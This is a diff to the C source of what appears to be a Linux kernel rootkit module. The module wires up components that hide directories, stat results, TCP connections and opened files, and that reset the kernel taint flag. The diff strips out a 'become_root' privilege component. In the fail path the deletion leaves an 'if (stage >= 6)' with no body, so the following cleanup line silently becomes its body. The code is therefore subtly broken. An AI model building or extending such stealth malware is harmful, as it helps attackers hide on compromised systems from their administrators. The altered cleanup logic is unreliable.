@@ -1,6 +1,5 @@
 #include "include/core.h"
 #include "include/reset_tainted.h"
-#include "include/become_root.h"
 #include "include/hiding_directory.h"
 #include "include/hiding_stat.h"
 #include "include/hiding_tcp.h"
@@ -182,7 +181,6 @@ static int __init nch_init(void)
 #endif
     stage = 5;
 #ifndef CORE_MIN
-    ret |= become_root_init();
     if (ret) goto fail;
 #endif
     stage = 6;
@@ -334,7 +332,6 @@ fail:
     if (stage >= 7)
         hiding_directory_exit();
     if (stage >= 6)
-        become_root_exit();
     if (stage >= 5)
         hiding_open_exit();
     if (stage >= 4)
@@ -421,7 +418,6 @@ static void __exit nch_exit(void)
     hiding_directory_exit();
 #endif
 #ifndef CORE_MIN
-    become_root_exit();
 #endif
 #ifndef CORE_MIN
     hiding_open_exit();
